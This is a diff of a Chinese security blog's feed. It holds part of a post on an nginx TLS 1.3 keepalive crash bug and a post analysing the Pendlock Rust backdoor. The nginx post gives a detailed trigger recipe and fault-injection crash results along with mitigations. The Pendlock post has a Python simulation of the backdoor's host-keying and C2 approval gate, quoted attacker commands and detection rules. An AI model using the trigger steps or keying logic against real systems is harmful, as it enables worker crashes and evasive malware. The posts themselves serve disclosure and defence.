+<p>为了精确填满发送缓冲，先测出不同配置下的阻塞阈值。默认配置下（客户端  <code>SO_RCVBUF=2048</code> ，服务端不显式设置 sndbuf），将静态响应从 20KB 逐步增加到 8MB，nginx 每次都在 <strong>2,031,356 字节</strong>附近卡住：2031350 可以完整落地，2032000 就会写不完。加上  <code>listen 127.0.0.1:8443 ssl sndbuf=65536;</code>  后，阈值降到 68.9KB 上下；改成  <code>sndbuf=8192</code> ，降到 9.7KB 上下。但用  <code>ss -tmi</code>  观察发现一个差异：服务端 Send-Q 显示 68126， <code>skmem</code>  里的 w 却已经是 125726， <code>tb</code>  为 131072。原因是<strong>内核按 skb truesize 记账</strong>，1KB 的分段每个 skb 实际占掉接近两倍内存，所以按字节算还剩 62KB 空位，按内核记账其实只剩 5KB，能不能写下去并不取决于 payload 的净字节数。</p>
+<h3 id="构造请求结束但写操作挂起的路径"><a class="anchor" href="#构造请求结束但写操作挂起的路径">#</a> 构造 “请求结束但写操作挂起” 的路径</h3>
+<p>反查状态机可以看到， <code>ngx_http_finalize_request(r, NGX_DONE)</code>  分支<strong>不检查</strong>  <code>r-&gt;buffered / c-&gt;buffered</code> ，会直接进入  <code>ngx_http_finalize_connection()</code> 。只要  <code>r-&gt;main-&gt;count == 1</code>  且  <code>r-&gt;keepalive</code>  为真，就会调用  <code>ngx_http_set_keepalive()</code> 。源码里能让连接带着未完成的写操作转入 keepalive 的入口正是这里，而  <code>ngx_http_discarded_request_body_handler()</code>  在丢弃完 body 后就会带着  <code>NGX_DONE</code>  调用它。</p>
+<p>据此设计的触发流程分为两步：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /big-&lt;N&gt;        →  把发送缓冲灌满，最后几十字节留给下面的 404 响应</span><br><span class="line">POST /p&lt;R&gt;（chunked）→  404，命中 error_page 做一次内部重定向，响应先写出去</span><br><span class="line">                        然后才轮到丢弃 body；body 的终止块 5\r\nAAAAA\r\n0\r\n\r\n</span><br><span class="line">                        要和 KeyUpdate 同一批到达，让 ngx_ssl_recv 里第一次 SSL_read</span><br><span class="line">                        拿 15 字节、第二次 SSL_read 正好撞上 KeyUpdate 而 WANT_WRITE</span><br></pre></td></tr></table></figure>
+<p>请求头不能和 body 一起发出，否则 nginx 一次  <code>recv</code>  会把它们同时读进  <code>r-&gt;header_in</code> ，chunked 解析器直接从缓冲里消耗掉那 15 字节（日志里表现为连串  <code>http chunked byte</code> ），根本走不到 SSL_read。需要等 404 响应写完之后，再单独发送 body 和 KeyUpdate。</p>
+<p>测试中还碰到一个容易忽略的限制： <code>keepalive_requests</code> 。在同一连接上循环请求  <code>/p&lt;R&gt;</code>  逐字节扫描响应大小时，前 99 次都正常，从第 100 次起响应头突然变为  <code>Connection: close</code> ，不再进入 keepalive。源码  <code>ngx_http_core_module.c</code>  的  <code>ngx_http_update_location_config()</code>  里写了这一行：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">&#125; <span class="keyword">else</span> <span class="keyword">if</span> (r-&gt;connection-&gt;requests &gt;= clcf-&gt;keepalive_requests) &#123;</span><br><span class="line">    r-&gt;keepalive = <span class="number">0</span>;</span><br></pre></td></tr></table></figure>
+<p>默认配置是  <code>keepalive_requests 100</code> ，到第 100 个请求就会主动关闭 keepalive。扫描前需要把它调大到几千，否则第 100 次之后都是在空跑。</p>
+<h3 id="实测卡在-27-字节窗口"><a class="anchor" href="#实测卡在-27-字节窗口">#</a> 实测卡在 27 字节窗口</h3>
+<p>满足所有前置条件后，日志稳定输出如下内容：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">http read discarded body</span><br><span class="line">SSL_read: 15</span><br><span class="line">SSL_read: -1</span><br><span class="line">SSL_get_error: 2                    ← 应答写下去了，WANT_READ</span><br><span class="line">http chunked byte: 35 0D 0A 41 ...  ← body 解析完</span><br><span class="line">http finalize request: -4, &quot;/e-60?&quot; a:1, c:1</span><br><span class="line">set http keepalive handler</span><br></pre></td></tr></table></figure>
+<p><code>http finalize request: -4</code>  对应的就是 NGX_DONE， <code>a:1</code>  说明 count 已经减到 1，随后进入  <code>set http keepalive handler</code> 。但连接带着已经被清空的  <code>saved_write_handler</code>  进了 keepalive，因为刚才那次 SSL_read 把 27 字节应答成功写出后又收到了 WANT_READ， <code>ngx_ssl_handle_recv()</code>  顺带恢复并清空了它。</p>
+<p>围绕这 27 字节做了大量参数组合测试： <code>big</code>  从 9400 扫到 10600，响应体 R 从 60 扫到 420， <code>SO_RCVBUF</code>  覆盖 1152 到 65536， <code>TCP_WINDOW_CLAMP</code>  覆盖 0 到 1024，搭配默认 / 65536 / 8192 三套 sndbuf，body 和 KeyUpdate 的发送间隔设为 0～10ms。随机跑了 900 组并外加几轮逐字节扫描， <code>SSL_read: want write</code>  依然一次也没有出现。响应写不出去的轮次全都停在  <code>SSL_get_error: 3</code> （SSL_write 阶段就阻塞了）；而响应能写进去的轮次，那 27 字节应答也一并写了进去。</p>
+<p>原因出在粒度上。客户端每次 ACK 会把接收窗口重新拉开（实测约 2KB），内核那侧的可用空间按千字节跳变；而 wmem 记账那侧又按 skb truesize 计费，每次也是几百字节一跳。两边粒度都远大于 27 字节，在无延迟干扰的纯回环环境里很难刚好卡进 [0,27)。真实网络中存在较大的 RTT、小窗口、TCP 重传以及窗口探测，才更容易出现公告所说的「send-buffer-full 与 keepalive 切换同时发生」的状态。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976813162-pbn5c-cve141128_patch_3hao.png?v=4" alt="1.30.9 的恢复检查流程" /></p>
+<h3 id="故障注入验证后半段崩溃"><a class="anchor" href="#故障注入验证后半段崩溃">#</a> 故障注入验证后半段崩溃</h3>
+<p>虽然纯回环环境很难撞进那 27 字节窗口，但后半段的「脏状态触发崩溃」可以单独验证。在测试构建的  <code>ngx_http_set_keepalive()</code>  中加入一行仅用于实验的故障注入：在执行  <code>c-&gt;data = hc</code>  和  <code>wev-&gt;handler = ngx_http_empty_handler</code>  之前，把当时仍为  <code>ngx_http_request_handler</code>  的  <code>c-&gt;write-&gt;handler</code>  写入  <code>c-&gt;ssl-&gt;saved_write_handler</code> ，模拟上一次  <code>SSL_read()</code>  WANT_WRITE 后请求直接进入 keepalive 的状态。客户端完成正常 TLS 1.3 握手并 GET 静态文件、读完响应后，再用 raw socket 在同一连接上发送 1 个字节  <code>0x17</code> （仅包含 TLS 记录头的首字节），使读事件把  <code>SSL_read</code>  推进  <code>SSL_ERROR_WANT_READ</code>  的恢复分支。</p>
+<p>1.30.8 的 debug 级日志里记录了相关函数地址：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[alert] ... FAULT-INJECT keepalive saved_write_handler=0x55E34A3741C7 wev=0x55E34A3741C7 c=0x55E35634CCB0</span><br><span class="line">[alert] ... FAULT-RESTORE(1.30.8) saved=0x55E34A3741C7 current_wev=0x55E34A37211B c=0x55E35634CCB0 data=0x55E356344360</span><br><span class="line">[alert] ... worker process 410247 exited on signal 11</span><br></pre></td></tr></table></figure>
+<p>用 nm 核对地址后 16 位可以看到： <code>ngx_http_request_handler</code>  位于  <code>0x6a1c7</code> ， <code>ngx_http_empty_handler</code>  位于  <code>0x6811b</code> 。 <code>saved</code>  确实是旧的 request handler，恢复时连接上的 handler 已经切成了 empty handler， <code>c-&gt;data</code> （ <code>0x...4360</code> ）也已指向  <code>ngx_http_connection_t</code> 。切到 notice 级日志再复跑一次拿到 core，gdb 回溯栈顶显示  <code>#0 0x1</code> 、 <code>#1 ngx_http_request_handler (ev=...) at src/http/ngx_http_request.c:2583</code> ，正好对应  <code>r-&gt;write_event_handler(r)</code> 。程序把 keepalive 的  <code>hc</code>  当成  <code>ngx_http_request_t</code>  按偏移取函数指针，最终跳转到  <code>0x1</code> 。</p>
+<p>把相同的注入和触发步骤放到 1.30.9 上： <code>saved</code>  依然是  <code>0x...42C7</code> （ <code>ngx_http_request_handler</code> ），当前  <code>wev</code>  是  <code>0x...221B</code> （ <code>ngx_http_empty_handler</code> ），但日志中打印了  <code>FAULT-RESTORE(1.30.9) ... match=0</code> 。由于  <code>c-&gt;write-&gt;handler == ngx_ssl_write_handler</code>  不成立， <code>saved_write_handler</code>  被直接清零，没有把过期的 handler 装回去， <code>ngx_post_event</code>  调度的仍是  <code>ngx_http_empty_handler</code> ，worker 进程保持正常，未发生 signal 11。</p>
+<p>由此可见，1.30.9 拦住的正是恢复分支里的  <code>if (c-&gt;write-&gt;handler == ngx_ssl_write_handler)</code>  条件。只要 handler 已经被 keepalive 替换成  <code>ngx_http_empty_handler</code> ，陈旧的  <code>ngx_http_request_handler</code>  就再也无法被写回  <code>c-&gt;write-&gt;handler</code> 。前端那 27 字节的  <code>SSL_read: want write</code>  在这次实验里没能触发（900 组随机参数和逐字节扫描结果都是 0），但只要它发生，1.30.8 就会走入上述崩溃路径，而 1.30.9 会在这里截断。</p>
+<h3 id="1309-拦截的具体位置"><a class="anchor" href="#1309-拦截的具体位置">#</a> 1.30.9 拦截的具体位置</h3>
+<p>对 8444 端口的 1.30.9 发送同样请求时，即使 WANT_WRITE 后应用半路更换了 handler（比如换成 keepalive 的 empty_handler），恢复分支也会因为  <code>c-&gt;write-&gt;handler != ngx_ssl_write_handler</code>  而只清空  <code>saved_write_handler</code> ，不恢复  <code>ngx_http_request_handler</code> ， <code>ngx_post_event(c-&gt;write)</code>  也就不会挂上错误的回调。如果 handler 仍然是替代品（没有被应用改写过），恢复逻辑照常执行，不影响原有行为。</p>
+<p>此外，补丁顺带修改了保存条件，其实也暴露了另一个隐蔽问题：旧代码只要应用改过一次 handler， <code>saved_write_handler == NULL</code>  就不再成立，导致替代品无法再次安装，写事件会持续落到其他 handler 上，TLS 层停摆。这虽不会崩溃，但会造成连接级卡死，只是公告里没有展开说明。</p>
+<h3 id="排查与缓解建议"><a class="anchor" href="#排查与缓解建议">#</a> 排查与缓解建议</h3>
+<ul>
+<li>核对版本：1.13.0 到 1.30.8、1.31.0 到 1.31.10 均受影响，1.30.9 和 1.31.11 起已修复。</li>
+<li>禁用 TLS 1.3（ <code>ssl_protocols TLSv1.2;</code> ）可以规避 KeyUpdate 路径，但代价很大，官方也仅将其作为最后手段。</li>
+<li>监控上最直接的信号是 worker 异常重启：关注 master 日志里的  <code>worker process &lt;pid&gt; exited on signal 11</code> ，或者 systemd 下的  <code>nginx.service: worker process exited, code=dumped</code> 。告警规则盯住 worker respawn 频率，比盯着 5xx 更敏感。</li>
+<li><code>keepalive_timeout 0</code>  理论上会让  <code>r-&gt;keepalive</code>  置 0，从而绕开  <code>ngx_http_finalize_connection()</code>  里的  <code>ngx_http_set_keepalive()</code> ，阻断这条路径（这一点未在实验里验证）。但放弃 keepalive 的性能代价远高于升个小版本，不建议用来替代升级。</li>
+</ul>
+<div class="note info">
+<p>想确认实例有没有触发过这个问题，查 master 的 error log 比 access log 有效得多。worker 崩溃会留下  <code>[alert]</code>  级别日志并带  <code>worker process &lt;pid&gt; exited on signal 11</code> ，而访问日志里通常看不到异常，客户端只会遇到连接被重置。</p>
+</div>
+<h3 id="当前复现进度"><a class="anchor" href="#当前复现进度">#</a> 当前复现进度</h3>
+<p>自然路径的前半段尚未在回环环境中触发：900 组随机参数加逐字节扫描， <code>SSL_read: want write</code>  计数一直为 0，所以端到端命中 27 字节窗口这一步仍待验证。不过后半段已经在测试构建里实测确认：通过故障注入把  <code>saved_write_handler</code>  保留进 keepalive，再触发一次  <code>SSL_ERROR_WANT_READ</code> ，1.30.8 会稳定触发 SIGSEGV（core 文件中  <code>ngx_http_request_handler</code>  的  <code>r-&gt;write_event_handler(r)</code>  跳转到  <code>0x1</code> ），1.30.9 则因为  <code>c-&gt;write-&gt;handler == ngx_ssl_write_handler</code>  判断为  <code>match=0</code>  而安全忽略。如果后续想进一步击中前半段，可以尝试三个思路：把 404 的 error_page 文件按 1 字节步进在同一连接里循环测试，减少建连时的窗口波动；用  <code>tc netem</code>  给回环接口加几十毫秒延迟让发送窗口停滞在零；或者把客户端的  <code>TCP_WINDOW_CLAMP</code>  压到 128 字节以下，把窗口变化粒度降到字节级。一旦成功命中，日志里会先出现  <code>SSL_read: want write</code> 。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>nginx</tag>
+        <tag>TLS 1.3</tag>
+        <tag>CVE-2026-141128</tag>
+        <tag>事件驱动</tag>
       </tags>
   </entry>
   <entry>
@@ -3068,71 +3068,6 @@
         <tag>漏洞分析</tag>
         <tag>Node.js</tag>
         <tag>沙箱逃逸</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Pendlock 后门是怎样把样本锁死在目标主机上的</title>
-    <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
-    <content><![CDATA[<h2 id="被端侧拦下三次的投递过程"><a class="anchor" href="#被端侧拦下三次的投递过程">#</a> 被端侧拦下三次的投递过程</h2>
-<p>Bitdefender 在 12 月公开了 Rust 后门 Pendlock 的分析。英国一家机构在 10 月 13 日 11:55 落地  <code>C:\Users\Public\kcinst32.dll</code> ，11:57 由服务拉起  <code>cmd.exe /c start C:\Users\Public\kcinst.exe</code> （SYSTEM 权限），12:21 换第二版重试；9 天后 10 月 22 日 16:23 又换第三版，16:24 再次启动。三次 loader 都被端侧拦下，植入体一直没能运行，但攻击者没有停下换版本的节奏。</p>
-<a id="more"></a>
-<p>这条投递链各段都能在报告里对上：loader  <code>KcInst32.dll</code>  只有 18,944 字节，导出函数  <code>KcPostInstall</code>  是空的，逻辑都在  <code>DllMain</code>  里。它读取同目录的  <code>unknown.ico</code> （154 KB 的 Donut shellcode，Chaskey-CTR 加密），解密出约 200 KB 的 Rust stager，映射进隐藏且挂起的  <code>msiexec.exe</code>  里执行。stager 自带静态链接的 mbedTLS 1.2，直接通过 Winsock 发送  <code>POST /api/v2/sdk/init</code> ，User-Agent 写成  <code>WorkspaceCloud-SDK/4.2.1</code> ，C2 放在 CloudFront 后面。最终植入体是 515 KB 的 Rust DLL，编译时间 2026-09-20 04:32 UTC，比 stager 晚 10 分钟，包含 40 条命令。</p>
-<p>入侵入口被怀疑是内网的 AhsayCBS 备份服务器，对应 CVE-2026-105133 与 CVE-2026-105134。厂商热修发布于 10 月 12 日，恰好在首次投递前一天，不过报告也说明这只是时间窗口吻合，没有直接证据。</p>
-<p>这套样本对抗沙箱和哈希情报的思路比较明确：严格控制载荷的解密与下发条件，离开目标环境就直接退出。</p>
-<h2 id="四层过滤机制"><a class="anchor" href="#四层过滤机制">#</a> 四层过滤机制</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797969979371-z1q22-pendlock-layers.png?v=2" alt="Pendlock 四层过滤示意" /></p>
-<p><strong>第一层，loader 绑域。</strong> 第三版 loader 会读取本机的 AD DNS 域名，计算 SHA-256 后和内置哈希比对；对不上就静默返回，宿主进程照常运行，既不报错也不崩溃。匹配后，再用「域名 + 载荷头部盐」的 SHA-256 切出 AES-128-CBC 的 key 和 IV。因为域名没有明文写在 loader 里，样本副本脱离目标内网就无法解密。代价是攻击者在构建前必须已经拿到目标的内部域名。</p>
-<p><strong>第二层，C2 审批等待。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后放进  <code>d</code>  字段， <code>fp</code>  实际是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 只有四种响应： <code>pending</code> （≤256 字节，睡眠 14.6~25.4 秒后再询问，实现为  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （直接退出）、大于 256 字节（视为加密载荷），以及其他内容（重试，连续失败三次后重新解析域名）。沙箱运行时通常只会停在反复  <code>pending</code>  或  <code>denied</code> 。</p>
-<p><strong>第三层，植入体绑单机。</strong> 配置块长 1024 字节，使用 AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 存放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配会在任何规避或网络代码执行前直接调用  <code>ExitProcess(0)</code> 。v2.5.3 相比 v2.5.2，在 1,243 个函数里有 1,240 个完全相同，只新增了两个函数并改动一处启动调用，可见加锁改动很小。</p>
-<p><strong>第四层，每次下载重加密。</strong> Bitdefender 间隔半小时从活 C2 取了两次载荷，两份文件除加密配置块及解开它的 key 外完全一致。C2 每次下发都会现生成随机 key 重封装配置，导致同一主机两次拿到的文件哈希也不同，基于哈希的情报共享也就失效了。</p>
-<div class="note warning">
-<p>第四层算不上真正的锁。key 会随文件一起下发，拿到文件就能解开配置，所以它主要干扰的是把同一个哈希复用给下一位受害者。真正让副本在其他机器上跑不起来的是第一层和第三层。</p>
-</div>
-<h2 id="在-linux-上模拟四层逻辑"><a class="anchor" href="#在-linux-上模拟四层逻辑">#</a> 在 Linux 上模拟四层逻辑</h2>
-<p>公开报告把协议和字段都写清楚了，下面用一段 160 行的 Python 脚本在 Linux 上模拟核心判定逻辑。脚本不联网，也不接触真实样本，只分成三段： <code>loader_build/loader_open</code>  负责域校验， <code>seal_config/implant_run</code>  负责主机名绑定， <code>C2.poll</code>  负责等待与重加密。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
-<p>等待分支按报告里的时序实现： <code>pending</code>  时睡眠  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接退出，批准后每次生成新的 32 字节 AES-GCM key 重新封装。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
-<p>在 Linux 上的原始输出如下：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
-<p>沙箱两次轮询实际耗了 23.5 秒和 38.4 秒（每轮随机 14.6~25.4 秒，外加脚本开销）。同一主机两次下载的哈希分别为  <code>ccdbc5f9…</code>  和  <code>d4ea203d…</code> ，内层配置字节完全相同，只是外层 key 变了；两份在原主机运行都返回 0，拷到  <code>OTHER-PC</code>  都返回 3。从编写到跑完耗时不到 10 分钟，这套校验和重加密本身实现起来并不复杂，真正有门槛的是前期获取目标内部域名以及初始投递。</p>
-<h2 id="复现和排查时容易弄错的地方"><a class="anchor" href="#复现和排查时容易弄错的地方">#</a> 复现和排查时容易弄错的地方</h2>
-<ol>
-<li><strong>哈希大小写。</strong> Windows 的  <code>GetComputerNameW</code>  返回的计算机名通常为大写。脚本初版直接取  <code>socket.gethostname()</code>  的小写值去比对，同一台机器也返回了  <code>exit=3</code> 。分析样本复算 keying 哈希对不上时，可以先检查大小写和字符编码，再确认 keying 模式。</li>
-<li><strong>判载荷看长度，不看内容。</strong> 按报告描述，只有 HTTP 200 且响应 ≤256 字节时才会检查里面是不是  <code>pending</code> / <code>denied</code> ；超过 256 字节就直接视为载荷。如果反过来按 JSON 能否解析来分流，遇到畸形载荷就会判错分支。</li>
-<li><strong> <code>pending</code>  的阈值和重试。</strong>  <code>14600 + rand() % 10801</code>  毫秒意味着 15~25 秒轮询一次，连续失败三次会丢弃缓存的 C2 地址并重新解析域名。沙箱若只观察 60 秒就认定没有外联，会漏掉后面的轮询。</li>
-<li><strong>重加密不影响同机运行。</strong> 上面的输出专门打印了  <code>内层配置相同? True</code> ：同主机两份载荷都能运行，说明重加密只改变文件哈希。单凭「每次哈希不同」判断副本失效容易误读。</li>
-<li><strong>反射加载后的头部擦除。</strong> stager 映射 DLL 后会抹掉 PE 头，内存扫描按 MZ/PE 特征找模块容易漏报，报告更建议关注进程行为。</li>
-</ol>
-<h2 id="基于行为的检测规则"><a class="anchor" href="#基于行为的检测规则">#</a> 基于行为的检测规则</h2>
-<p>报告里提到攻击者可以更换每个副本的哈希，却很难省掉创建宿主进程和发起外联这两个动作。按这个思路写了个小脚本  <code>hunt_pendlock.py</code> ，用六条行为规则扫描 JSONL 事件流，测试集包含 10 条合成事件（4 条正常、6 条恶意）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[S1] 2026-10-13T11:57:02Z host=srv-bak01 服务安装指向 Users\Public 下的 cmd 启动</span><br><span class="line">[S6] 2026-10-13T11:57:02Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line">[S2] 2026-10-13T11:57:04Z host=srv-bak01 msiexec 以挂起且无 /i /x 参数启动（sacrificial process）</span><br><span class="line">[S4] 2026-10-13T11:57:05Z host=srv-bak01 服务器直接向 1.1.1.1 / 8.8.8.8 发 53 端口 DNS</span><br><span class="line">[S5] 2026-10-13T11:57:06Z host=srv-bak01 SDK 伪装 UA 打 /api/v2/sdk/init</span><br><span class="line">[S3] 2026-10-13T12:20:44Z host=srv-ita02 wsmprovhost 不带 -Embedding 启动</span><br><span class="line">[S6] 2026-10-13T12:21:10Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line"></span><br><span class="line">scanned=10 hits=7</span><br></pre></td></tr></table></figure>
-<p>4 条正常事件（ <code>svchost.exe -k netsvcs</code>  服务、 <code>explorer.exe</code>  启动、内网 DNS、普通浏览器 UA）零命中，6 条恶意事件命中 7 次（S1 和 S6 同时触发了同一条服务安装）。这些规则不依赖文件哈希、域名或完整 UA 值，更换 build 或 CloudFront 域名后依然生效。</p>
-<div class="note info">
-<p>六条规则对应的事件源：Sysmon EID 1（进程创建，关注  <code>suspended</code>  与命令行中是否缺少  <code>/i</code> 、 <code>-Embedding</code> ）、EID 13 注册表（服务项）、Windows System 日志 7045（服务安装，结合 10 秒内删除的时间窗）、Sysmon EID 22（DNS 查询，留意服务器直连  <code>1.1.1.1</code> / <code>8.8.8.8</code> ）、TLS 代理日志（ <code>WorkspaceCloud-SDK/4.2.1</code> 、 <code>/api/v2/sdk/init</code> ）。</p>
-</div>
-<h2 id="防守排查建议"><a class="anchor" href="#防守排查建议">#</a> 防守排查建议</h2>
-<p>按投入产出比整理报告里的防御建议：</p>
-<ol>
-<li><strong>关注异常宿主进程行为。</strong> 新建的系统进程处于挂起状态且缺少常规参数（ <code>msiexec</code>  无  <code>/i</code>  或  <code>/x</code> 、 <code>wsmprovhost</code>  无  <code>-Embedding</code> ），紧接着发起外联。英国版用的是  <code>msiexec.exe</code> ，意大利版用的是  <code>wsmprovhost.exe</code> 。排查时需先梳理软件分发工具的基线，避免把正常安装混进来。</li>
-<li><strong>短命服务与 Public 目录批处理。</strong>  <code>gethostsystem</code>  这类提权通常在几秒内创建服务、执行  <code>C:\Users\Public</code>  下的  <code>.bat</code> ，随后删掉服务。7045 事件里出现  <code>ImagePath</code>  指向  <code>cmd.exe</code>  加 Public 目录批处理时可以直接告警。</li>
-<li><strong>收口服务器出站 DNS。</strong> stager 的域名解析顺序为缓存、直连  <code>1.1.1.1</code> / <code>8.8.8.8</code>  的 UDP 53、DoH、系统解析器。把服务器出站 DNS 强制收敛到内网解析器，可以更容易留下查询记录。</li>
-<li><strong>留存内存和全流量。</strong> 已知样本共用一个静态 PSK（Bitdefender 未公开具体值），内层 AES-GCM key 由 HKDF-SHA256 从 PSK 派生，salt 为  <code>c2-framework-psk-salt-v1</code> ，info 为  <code>c2-encryption-key</code> 。如果外层 TLS 可解，内层理论上具备离线解密的条件，更适合作为事后取证手段。</li>
-<li><strong>收紧备份服务器的补丁与监控。</strong> 英国事件中的命令就源于备份服务器。此类机器通常存有较高权限的凭据，管理口应当放进管理员网段。</li>
-<li><strong>IOC 用来回溯历史日志。</strong> 公开 IOC 位于 Bitdefender 的  <code>malware-ioc</code>  仓库  <code>2026_12-pendlock-iocs.csv</code> ，含哈希与 build ID。考虑到每个副本哈希都可能变化，它更适合用于历史日志排查，直接拿来做实时拦截效果有限。</li>
-</ol>
-<div class="note success">
-<p>关键参数汇总：loader 18,944 字节、unknown.ico 154 KB、stager 约 200 KB、implant 515 KB / 40 条命令、3 个 loader 版本 / 9 天、pending 间隔 14.6~25.4 秒、载荷阈值 256 字节、配置块 1,024 字节、keying 模式 4 种、HKDF 输出 32 字节 AES-256-GCM key。行为规则 6 条，10 条合成事件命中 7 次、4 条正常事件零误报。</p>
-</div>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>恶意代码分析</tag>
-        <tag>Pendlock</tag>
-        <tag>免杀对抗</tag>
-        <tag>环境密钥</tag>
       </tags>
   </entry>
   <entry>
@@ -3479,6 +3414,71 @@
         <tag>uhttpd</tag>
         <tag>libubox</tag>
         <tag>越界写</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Pendlock 后门是怎样把样本锁死在目标主机上的</title>
+    <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
+    <content><![CDATA[<h2 id="被端侧拦下三次的投递过程"><a class="anchor" href="#被端侧拦下三次的投递过程">#</a> 被端侧拦下三次的投递过程</h2>
+<p>Bitdefender 在 12 月公开了 Rust 后门 Pendlock 的分析。英国一家机构在 10 月 13 日 11:55 落地  <code>C:\Users\Public\kcinst32.dll</code> ，11:57 由服务拉起  <code>cmd.exe /c start C:\Users\Public\kcinst.exe</code> （SYSTEM 权限），12:21 换第二版重试；9 天后 10 月 22 日 16:23 又换第三版，16:24 再次启动。三次 loader 都被端侧拦下，植入体一直没能运行，但攻击者没有停下换版本的节奏。</p>
+<a id="more"></a>
+<p>这条投递链各段都能在报告里对上：loader  <code>KcInst32.dll</code>  只有 18,944 字节，导出函数  <code>KcPostInstall</code>  是空的，逻辑都在  <code>DllMain</code>  里。它读取同目录的  <code>unknown.ico</code> （154 KB 的 Donut shellcode，Chaskey-CTR 加密），解密出约 200 KB 的 Rust stager，映射进隐藏且挂起的  <code>msiexec.exe</code>  里执行。stager 自带静态链接的 mbedTLS 1.2，直接通过 Winsock 发送  <code>POST /api/v2/sdk/init</code> ，User-Agent 写成  <code>WorkspaceCloud-SDK/4.2.1</code> ，C2 放在 CloudFront 后面。最终植入体是 515 KB 的 Rust DLL，编译时间 2026-09-20 04:32 UTC，比 stager 晚 10 分钟，包含 40 条命令。</p>
